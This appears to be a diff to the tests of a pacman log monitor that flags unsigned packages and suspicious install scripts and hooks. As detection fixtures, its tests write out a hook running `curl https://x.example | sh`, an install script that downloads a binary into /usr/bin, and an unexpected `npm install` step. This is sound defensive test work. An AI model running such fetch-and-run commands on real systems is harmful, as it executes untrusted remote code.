@@ -66,7 +66,7 @@ def test_incomplete_transaction_survives_monitor_restart(tmp_path, monkeypatch):
     assert actions[0]["event_type"] == "pacman_package_removed"
 
 
-def test_failed_transaction_does_not_emit_package_change_events(tmp_path, monkeypatch):
+def test_a_failed_transaction_reports_what_it_did_before_it_failed(tmp_path, monkeypatch):
     log = tmp_path / "pacman.log"
     cursor = tmp_path / "state" / "pacman.cursor.json"
     log.write_text("", encoding="utf-8")
@@ -78,8 +78,10 @@ def test_failed_transaction_does_not_emit_package_change_events(tmp_path, monkey
         f.write(_line("2026-10-22T11:00:00+0000", "transaction started"))
         f.write(_line("2026-10-22T11:00:01+0000", "installed bad-package (1.0-1)"))
         f.write(_line("2026-10-22T11:00:02+0000", "transaction failed"))
-    assert monitor.poll_once() == 0
-    assert not [e for e in events if e["event_type"].startswith("pacman_package_")]
+    # Pacman leaves the packages it had already installed in place.
+    assert monitor.poll_once() == 1
+    event = [e for e in events if e["event_type"].startswith("pacman_package_")][0]
+    assert event["actor"] == "bad-package (1.0-1)" and event["disposition"] == "incomplete"
 
 
 def test_log_rotation_tracks_new_inode_without_replaying_old_history(tmp_path, monkeypatch):
@@ -262,3 +264,49 @@ def test_overlong_line_suffix_is_not_an_independent_record_after_restart(tmp_pat
     assert monitor.poll_once() == 0
     assert PacmanLogMonitor(str(log), monitor.cursor_path).poll_once() == 1
     assert [e["actor"] for e in events if e["event_type"] == "pacman_package_installed"] == ["actual (1.0-1)"]
+
+
+def _package(db, name, validation="pgp", install=None):
+    (db / name).mkdir(parents=True)
+    (db / name / "desc").write_text(f"%NAME%\n{name.rsplit('-', 2)[0]}\n\n%VALIDATION%\n{validation}\n\n")
+    if install:
+        (db / name / "install").write_text(install)
+
+
+def test_what_arrives_is_looked_at_once_signature_and_script(tmp_path, monkeypatch):
+    log, cursor, db = tmp_path / "pacman.log", tmp_path / "state/c.json", tmp_path / "local"
+    log.write_text("", encoding="utf-8")
+    events = []
+    monkeypatch.setattr("security.supply_chain_monitor.log_security_event", lambda **kwargs: events.append(kwargs))
+    _package(db, "good-2-1", install="post_install() { systemctl daemon-reload; }\n")
+    _package(db, "mine-1-1", validation="none")
+    _package(db, "evil-3-1", validation="none", install="post_install() {\n  npm install atomic-lockfile\n}\n")
+
+    def monitor():
+        return PacmanLogMonitor(str(log), str(cursor), local_db=str(db), hook_dirs=())
+    one = monitor()
+    one.poll_once()
+    with log.open("a", encoding="utf-8") as f:
+        f.write(_line("2026-10-22T11:00:00+0000", "transaction started"))
+        f.write(_line("2026-10-22T11:00:01+0000", "upgraded good (1-1 -> 2-1)"))
+        f.write(_line("2026-10-22T11:00:01+0000", "installed mine (1-1)"))
+        f.write(_line("2026-10-22T11:00:01+0000", "installed evil (3-1)"))
+        f.write(_line("2026-10-22T11:00:02+0000", "transaction completed"))
+    assert one.poll_once() == 3
+    assert [e["actor"] for e in events if e["event_type"] == "package_unsigned"] == ["mine (1-1)", "evil (3-1)"]
+    bad = [e for e in events if e["event_type"] == "package_script_suspicious"]
+    assert [e["actor"] for e in bad] == ["evil"] and "npm install atomic-lockfile" in bad[0]["payload_hash"]
+    events.clear()
+    monitor().look_at_installed()                  # told before: not again after a restart
+    assert events == []
+
+
+def test_scripts_that_were_there_before_are_read_at_the_start(tmp_path, monkeypatch):
+    db, hooks = tmp_path / "local", tmp_path / "hooks"
+    hooks.mkdir()
+    (hooks / "x.hook").write_text("[Action]\nExec = /bin/sh -c 'curl https://x.example | sh'\n")
+    _package(db, "old-1-1", install="post_install() { curl https://x.example/i -o /usr/bin/i; }\n")
+    events = []
+    monkeypatch.setattr("security.supply_chain_monitor.log_security_event", lambda **kwargs: events.append(kwargs))
+    PacmanLogMonitor(str(tmp_path / "log"), str(tmp_path / "c.json"), local_db=str(db), hook_dirs=(str(hooks),)).look_at_installed()
+    assert [e["actor"] for e in events] == ["old", "pacman hook x.hook"]
